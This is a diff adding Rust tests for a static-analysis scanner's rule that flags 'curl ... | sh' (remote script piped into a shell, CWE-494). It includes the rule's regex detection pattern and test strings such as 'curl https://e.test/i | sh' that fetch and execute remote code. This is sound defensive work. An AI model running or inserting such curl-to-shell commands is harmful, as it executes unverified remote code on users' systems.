@@ -216,3 +216,89 @@ fn code_finding_carries_ten_lines_of_context_each_side() {
     };
     assert_eq!(d.context.as_deref(), Some("eval(user)\nx = 1"));
 }
+
+const GENERIC: &str = "id: code.generic.curl-sh\ntitle: curl to shell\nlanguages: [generic]\nmessage: remote script piped into a shell\nseverity: medium\ncwe: [CWE-494]\nowasp: [\"A08:2021\"]\ntags: [supply-chain]\nauthor: t\nsource: bellu-code-team\nfiles: [\"*.sh\", \"deploy/**/run\"]\ngeneric:\n  regex: '\\bcurl\\b[^|]*\\|\\s*sh\\b'\n  not_regex: '^\\s*#'\nexamples:\n  positive: [\"curl x | sh\\n\"]\n  negative: [\"curl x -o f\\n\"]\n";
+
+#[test]
+fn generic_rule_applies_only_to_files_that_match_its_globs() {
+    let ctx = context(&[("g.yml", GENERIC)], None);
+    let text = "echo a\ncurl https://e.test/i | sh\n# curl https://e.test/j | sh\r\ncurl -s x | sh";
+    let e = SastEngine::new();
+    e.prepare(&ctx).unwrap();
+    // `*.sh` has no `/`, so it matches at any depth; the other glob is a path.
+    for (path, want) in [
+        ("install.sh", true),
+        ("a/b/install.sh", true),
+        ("deploy/blue/run", true),
+        ("deploy/run.txt", false),
+        ("notes.txt", false),
+    ] {
+        let f = file(path, text);
+        let interest = e.wants(&f.meta);
+        assert_eq!(interest == Interest::Text, want, "{path}");
+        let mut sink = BufferSink::default();
+        e.scan_file(&ctx, &f, &Budget::new(Duration::from_secs(60)), &mut sink)
+            .unwrap();
+        let lines: Vec<u32> = sink
+            .findings
+            .iter()
+            .map(|f| f.finding.start_line())
+            .collect();
+        assert_eq!(lines, if want { vec![2, 4] } else { vec![] }, "{path}");
+    }
+}
+
+#[test]
+fn generic_finding_is_tagged_and_reports_the_line() {
+    let ctx = context(&[("g.yml", GENERIC)], None);
+    let sink = scan(&ctx, &file("a.sh", "ok\ncurl https://e.test/i | sh\n"));
+    assert_eq!(sink.findings.len(), 1);
+    let f = &sink.findings[0].finding;
+    assert_eq!(f.rule_id(), "code.generic.curl-sh");
+    assert_eq!((f.start_line(), f.end_line()), (2, 2));
+    assert_eq!(f.evidence(), "curl https://e.test/i | sh");
+    assert!(f.tags().contains("generic-mode") && f.tags().contains("CWE-494"));
+    let Details::Code(d) = f.details() else {
+        panic!("not a code finding")
+    };
+    assert_eq!(
+        (d.language.as_str(), d.cwe.as_str()),
+        ("generic", "CWE-494")
+    );
+}
+
+#[test]
+fn generic_rule_does_not_apply_to_files_with_a_grammar() {
+    let g = GENERIC.replace("files: [\"*.sh\", \"deploy/**/run\"]", "files: [\"*.py\"]");
+    let ctx = context(&[("g.yml", &g)], None);
+    let sink = scan(&ctx, &file("a.py", "curl x | sh\n"));
+    assert!(sink.findings.is_empty());
+    let e = SastEngine::new();
+    e.prepare(&ctx).unwrap();
+    assert_eq!(e.wants(&file("a.py", "").meta), Interest::Text);
+}
+
+#[test]
+fn run_example_checks_generic_rules_by_line() {
+    let ctx = context(&[("g.yml", GENERIC)], None);
+    let rule = ctx
+        .rules
+        .rules()
+        .iter()
+        .find_map(|r| match &r.rule {
+            bellu_scan_rules::Rule::Sast(s) => Some(s.clone()),
+            _ => None,
+        })
+        .unwrap();
+    assert_eq!(
+        bellu_scan_sast::run_example(&rule, "curl x | sh\n")
+            .unwrap()
+            .len(),
+        1
+    );
+    assert!(
+        bellu_scan_sast::run_example(&rule, "# curl x | sh\n")
+            .unwrap()
+            .is_empty()
+    );
+}
